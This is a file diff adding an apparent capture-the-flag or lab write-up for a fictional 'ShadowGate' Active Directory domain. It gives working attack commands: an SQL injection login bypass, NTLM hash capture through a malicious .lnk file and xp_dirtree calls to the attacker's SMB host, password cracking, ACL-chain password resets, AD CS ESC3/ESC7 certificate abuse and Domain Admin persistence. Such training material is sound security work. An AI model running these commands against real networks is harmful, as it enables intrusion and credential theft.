@@ -1,0 +1,387 @@
+#+TITLE: ShadowGate2
+#+AUTHOR: 
+#+DATE: 2026-12-17
+#+OPTIONS: toc:2 num:t
+#+STARTUP: showall
+
+* Scenario
+ShadowGate provides cybersecurity solutions for global enterprises. They are
+preparing for SOC 2 certification and hired us to perform an internal network
+penetration test. We are given VPN access only, no credentials.
+
+*Objective:* find all vulnerabilities and, if possible, escalate to Domain Admin.
+
+* Summary of the Attack Path
+#+begin_example
+Recon
+  → Web: dev vhost, SQLi login bypass, upload portal
+  → mitch.r      (NTLM capture via .lnk + Responder → hashcat)
+  → milo.w       (ForceChangePassword)
+  → svc_mssql    (WriteOwner → owner → WriteDACL → GenericAll → set password)
+  → bogdan.r     (MSSQL xp_dirtree coerced auth → Responder → hashcat)
+  → oscar.m      (GenericAll; clear logonHours restriction)
+  → sam.h        (restore deleted account → it-support GenericAll → set password)
+  → AD CS ESC3   (Enrollment Agent → cert on behalf of Administrator)
+  → Administrator / Domain Admin
+#+end_example
+
+* Environment
+| Item          | Value                                        |
+|---------------+----------------------------------------------|
+| Domain        | shadowgate.local                             |
+| DC            | SG-DC01.shadowgate.local (<DC_IP>)           |
+| CA            | Shadowgate-CA                                |
+| Notable ports | 53, 88, 389, 445, 1433/54311 (MSSQL), 5985   |
+| Not present   | LDAPS 636 (important — forces ~-ldap-scheme ldap~) |
+
+#+begin_quote
+Add to ~/etc/hosts~ before starting:
+#+begin_src
+<DC_IP>   SG-DC01.shadowgate.local shadowgate.local SG-DC01 dev.shadowgate.local
+#+end_src
+#+end_quote
+
+* Recon
+** Port Scan
+#+begin_src bash
+rustscan -b 500 -a <DC_IP> --top -- -sC -sV -Pn
+#+end_src
+
+Key findings: Domain Controller for =shadowgate.local=, two MSSQL 2019 instances
+(1433/54311), WinRM (5985), RDP (3389), and AD CS present (LDAP/GC certs issued
+by =Shadowgate-CA=). No LDAPS on 636.
+
+** SMB
+Anonymous/guest auth fails (account disabled):
+#+begin_src bash
+nxc smb <DC_IP> -u guest -p '' --shares
+#+end_src
+
+** Web — VHOST discovery
+Port 80 shows a static site; a team page leaks employee names/roles. VHOST
+fuzzing reveals =dev=:
+#+begin_src bash
+ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt \
+     -H "Host: FUZZ.shadowgate.local" -u http://shadowgate.local -fw 23964
+#+end_src
+
+=dev.shadowgate.local= hosts a file-upload portal behind a login. Critically, it
+states:
+
+#+begin_quote
+Security Review: All uploaded files are reviewed and processed by mitch.r
+#+end_quote
+
+This is the hook for an NTLM coercion attack.
+
+* Initial Access
+** SQL Injection — login bypass
+Payload in the username field:
+#+begin_src
+admin' AND 1=1 -- -
+#+end_src
+
+#+begin_quote
+*Why it works:* the quote you type closes the quote the app already opened
+(~'admin'~). ~AND 1=1~ is always true, so the WHERE clause matches every row;
+the app logs you in as the *first* row returned — which happens to be
+=mitch.r=. The trailing ~-- -~ comments out the rest of the query (the password
+check).
+#+end_quote
+
+We land on =/upload/upload.aspx=.
+
+** NTLM capture → mitch.r
+Generate malicious files that reference our SMB server:
+#+begin_src bash
+python3 ntlm_theft.py -g all -s <TUN0_IP> -f project
+#+end_src
+
+Start Responder and upload the generated =.lnk=:
+#+begin_src bash
+responder -I tun0
+#+end_src
+
+#+begin_quote
+*Why a .lnk works:* the shortcut's icon points to ~\\<TUN0_IP>\share\icon.ico~.
+To render the icon, Windows reaches out over SMB — no click needed, just
+browsing the folder. When mitch.r "reviews" the upload, Windows auto-authenticates
+to our Responder using mitch.r's credentials.
+#+end_quote
+
+Responder captures mitch.r's NTLMv2. Crack it offline:
+#+begin_src bash
+hashcat -a0 -m5600 mitchr.hash /usr/share/wordlists/rockyou.txt
+#+end_src
+
+#+begin_quote
+*Concept — what you captured:* NTLMv2 is a challenge/response, *not* the raw NT
+hash. It cannot be used for pass-the-hash; it must be *cracked*. (Distinct from a
+Windows *token*, which is abused later via impersonation.)
+#+end_quote
+
+Validate:
+#+begin_src bash
+nxc smb SG-DC01.shadowgate.local -u mitch.r -p '<REDACTED>' --shares
+#+end_src
+
+* Domain Enumeration (BloodHound)
+#+begin_src bash
+bloodhound-ce.py -u mitch.r -p '<REDACTED>' -d shadowgate.local \
+  -dc SG-DC01.shadowgate.local -ns <DC_IP> -c All --zip
+#+end_src
+
+From mitch.r we have:
+- =ForceChangePassword= over =milo.w= and =ryan.j=.
+- Path to =svc_mssql= via =milo.w= (=WriteOwner=).
+
+* Privilege Path: milo.w → svc_mssql
+** milo.w (ForceChangePassword)
+#+begin_src bash
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u mitch.r -p '<REDACTED>' set password 'milo.w' 'Pwned123@!'
+#+end_src
+
+** svc_mssql (WriteOwner chain)
+#+begin_quote
+*Concept — WriteOwner ≠ password reset.* WriteOwner only lets you set a new
+owner. The escalation is a 4-link chain:
+~WriteOwner → become owner → (owner implies WriteDACL) → grant yourself GenericAll → reset password~.
+#+end_quote
+
+#+begin_src bash
+# 1. take ownership
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u milo.w -p 'Pwned123@!' set owner 'svc_mssql' 'milo.w'
+
+# 2. grant full control
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u milo.w -p 'Pwned123@!' add genericAll 'svc_mssql' 'milo.w'
+
+# 3. reset the password
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u milo.w -p 'Pwned123@!' set password 'svc_mssql' 'Pwned123@!'
+#+end_src
+
+* MSSQL → bogdan.r
+svc_mssql is a Windows account, so use ~-windows-auth~ (NTLM), not SQL auth:
+#+begin_src bash
+mssqlclient.py 'shadowgate.local/svc_mssql:Pwned123@!'@<DC_IP> -windows-auth
+#+end_src
+
+No DB access, no =xp_cmdshell=. Fall back to coerced authentication with
+=xp_dirtree=. Start Responder, then from the SQL prompt:
+#+begin_src sql
+EXEC xp_dirtree '\\<TUN0_IP>\share';
+#+end_src
+
+#+begin_quote
+*Concept — whose hash?* The outbound SMB auth is made by the *SQL Server service
+account*, which in this lab is =bogdan.r= — not the user in your SQL session. You
+steal bogdan.r's NTLMv2.
+#+end_quote
+
+Crack and validate:
+#+begin_src bash
+hashcat -a0 -m5600 bogdanr.hash /usr/share/wordlists/rockyou.txt
+nxc smb SG-DC01.shadowgate.local -u bogdan.r -p '<REDACTED>' --shares
+#+end_src
+
+* bogdan.r → oscar.m
+bogdan.r has =GenericAll= over =oscar.m= (and =daniel.r=). oscar.m is a member of
+=shadow-gate-it-support= (high value).
+
+#+begin_src bash
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u bogdan.r -p '<REDACTED>' set password 'oscar.m' 'Pwned123@!'
+#+end_src
+
+Login fails with =STATUS_INVALID_LOGON_HOURS=.
+
+#+begin_quote
+*Concept — logonHours.* This is a *time* restriction, not a password problem. The
+=logonHours= attribute is a 21-byte bitmask (7×24). With GenericAll, clear it to
+remove all restrictions:
+#+end_quote
+
+#+begin_src bash
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u bogdan.r -p '<REDACTED>' set object oscar.m logonHours
+#+end_src
+
+Now authenticate and grab the user flag:
+#+begin_src bash
+nxc smb SG-DC01.shadowgate.local -u oscar.m -p 'Pwned123@!' --shares
+evil-winrm -i <DC_IP> -u oscar.m -p 'Pwned123@!'
+# C:\Users\oscar.m\Desktop\user.txt
+#+end_src
+
+* Restoring sam.h
+BloodHound shows no further path. Enumerate writable objects directly:
+#+begin_src bash
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u oscar.m -p 'Pwned123@!' get writable
+#+end_src
+
+#+begin_quote
+*Why BloodHound missed it:* BloodHound does not enumerate *deleted* (tombstoned)
+objects. =sam.h= was a deleted account we have full control over
+(CREATE_CHILD / WRITE / WRITE_OWNER / WRITE_DACL). A leftover mail
+(=termination_notice_sam_h.eml=) confirms sam.h was the former "Manage-CA
+officer" — the AD CS lead.
+#+end_quote
+
+Restore the account:
+#+begin_src bash
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u oscar.m -p 'Pwned123@!' set restore 'sam.h'
+#+end_src
+
+Re-run BloodHound (now sam.h exists): =shadow-gate-it-support= has =GenericAll=
+over sam.h, so reset its password via oscar.m:
+#+begin_src bash
+bloodyAD --host SG-DC01.shadowgate.local -d shadowgate.local \
+  -u oscar.m -p 'Pwned123@!' set password 'sam.h' 'Pwned123@!'
+#+end_src
+
+* AD CS Enumeration
+#+begin_quote
+LDAPS (636) is closed, so force plain LDAP with ~-ldap-scheme ldap~.
+Certipy results are *relative to the authenticating user* — enumerate as sam.h.
+#+end_quote
+
+#+begin_src bash
+certipy-ad find -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -dc-ip <DC_IP> -target SG-DC01.shadowgate.local \
+  -vulnerable -stdout -ldap-scheme ldap
+#+end_src
+
+Findings:
+- *ESC3* — template =Shadowgate-EnrollmentAgent= has the *Certificate Request
+  Agent* EKU; sam.h is an enrollable principal.
+- *ESC7* — sam.h has dangerous permissions (ManageCA) on the CA.
+
+* Privilege Escalation via ESC3 (intended path)
+#+begin_quote
+*Concept — ESC3.* An "Enrollment Agent" certificate can request certificates
+*on behalf of other users*. We enroll one as sam.h, then use it to request a
+cert as Administrator. A cert with Client Authentication EKU *is* an identity.
+#+end_quote
+
+** Step 1 — obtain the Enrollment Agent certificate
+#+begin_src bash
+certipy-ad req \
+  -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -dc-ip <DC_IP> -target SG-DC01.shadowgate.local \
+  -ca 'Shadowgate-CA' -template 'Shadowgate-EnrollmentAgent' \
+  -ldap-scheme ldap
+# → sam.h.pfx
+#+end_src
+
+** Step 2 — request a cert on behalf of Administrator
+#+begin_src bash
+certipy-ad req \
+  -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -dc-ip <DC_IP> -target SG-DC01.shadowgate.local \
+  -ca 'Shadowgate-CA' -template 'User' \
+  -on-behalf-of 'SHADOWGATE\Administrator' \
+  -pfx 'sam.h.pfx' -ldap-scheme ldap
+# → administrator.pfx
+#+end_src
+
+** Step 3 — authenticate as Administrator
+#+begin_quote
+Kerberos PKINIT may fail here with =KDC_ERR_PADATA_TYPE_NOSUPP= (KDC has no
+PKINIT support). Fall back to certificate-based LDAP (Schannel) with
+~-ldap-shell~.
+#+end_quote
+
+#+begin_src bash
+certipy-ad auth -pfx 'administrator.pfx' -dc-ip <DC_IP> \
+  -ldap-scheme ldap -ldap-shell
+#+end_src
+
+Result:
+#+begin_example
+[*] Authenticated to '<DC_IP>' as: u:SHADOWGATE\Administrator
+# whoami
+u:SHADOWGATE\Administrator
+#+end_example
+
+#+begin_quote
+*Domain vs local:* the cert SID is ~S-1-5-...-500~ built on the *domain* SID, and
+the shell shows =SHADOWGATE\Administrator= (not =SG-DC01\...=). This is the
+*domain* Administrator. On a DC there is no separate local SAM, so this equals
+Domain/Enterprise Admin.
+#+end_quote
+
+** Persistence from the LDAP shell
+The ~-ldap-shell~ is certipy's own LDAP shell, not cmd — use ~help~ for commands:
+#+begin_src
+add_user_to_group sam.h "Domain Admins"
+#+end_src
+
+Then log in as a Domain Admin:
+#+begin_src bash
+evil-winrm -i <DC_IP> -u sam.h -p 'Pwned123@!'
+# C:\Users\Administrator\Desktop\root.txt
+#+end_src
+
+* Alternative Path: ESC7
+sam.h holds ManageCA. Add self as officer, enable SubCA, submit + approve a
+request with Administrator's SID, retrieve, and authenticate.
+#+begin_src bash
+# 1. become CA officer
+certipy-ad ca -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -ns <DC_IP> -target SG-DC01.shadowgate.local \
+  -ca 'Shadowgate-CA' -add-officer 'sam.h' -ldap-scheme ldap
+
+# 2. enable the SubCA template
+certipy-ad ca -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -ns <DC_IP> -target SG-DC01.shadowgate.local \
+  -ca 'Shadowgate-CA' -enable-template 'SubCA' -ldap-scheme ldap
+
+# 3. request (will be denied → note the Request ID)
+certipy-ad req -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -dc-ip <DC_IP> -target SG-DC01.shadowgate.local \
+  -ca 'Shadowgate-CA' -template 'SubCA' \
+  -upn 'administrator@shadowgate.local' \
+  -sid '<ADMIN_SID>' -ldap-scheme ldap
+
+# 4. approve the pending request
+certipy-ad ca -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -ns <DC_IP> -target SG-DC01.shadowgate.local \
+  -ca 'Shadowgate-CA' -issue-request '<ID>' -ldap-scheme ldap
+
+# 5. retrieve the issued certificate
+certipy-ad req -u 'sam.h@shadowgate.local' -p 'Pwned123@!' \
+  -dc-ip <DC_IP> -target SG-DC01.shadowgate.local \
+  -ca 'Shadowgate-CA' -retrieve '<ID>' -ldap-scheme ldap
+
+# 6. authenticate
+certipy-ad auth -pfx 'administrator.pfx' -dc-ip <DC_IP> \
+  -ldap-scheme ldap -ldap-shell
+#+end_src
+
+* Key Takeaways
+- *SQLi bypass:* your quote closes the app's quote; ~1=1~ matches all rows → first
+  row logs in.
+- *Coerced auth (.lnk / xp_dirtree):* force an outbound SMB auth to Responder;
+  NTLMv2 must be *cracked* (≠ pass-the-hash, ≠ token).
+- *ACL chains:* WriteOwner → owner → WriteDACL → GenericAll → password. Each AD
+  edge is one literal right.
+- *xp_dirtree* leaks the *service account's* hash, not the SQL session user's.
+- *logonHours* = time lock, not a password issue; clear with GenericAll.
+- *Certipy is user-relative:* "vulnerable" means exploitable with the creds you
+  pass — enumerate as the principal that holds the rights.
+- *BloodHound is a partial, dated snapshot:* it misses deleted objects and some
+  ACLs. Use ~bloodyAD get writable~ / ~dacledit~ for raw DACLs; re-collect after
+  changing the domain.
+- *AD CS ESC3:* an Enrollment Agent cert requests certs on behalf of anyone; a
+  cert is an identity.
+- *No LDAPS?* force ~-ldap-scheme ldap~. *PKINIT unsupported?* use ~-ldap-shell~.
+
+* Tools Used
+=rustscan=, =nmap=, =nxc (NetExec)=, =ffuf=, =responder=, =ntlm_theft=,
+=hashcat=, =bloodhound-ce.py=, =bloodyAD=, =mssqlclient.py=, =certipy-ad=,
+=evil-winrm=.
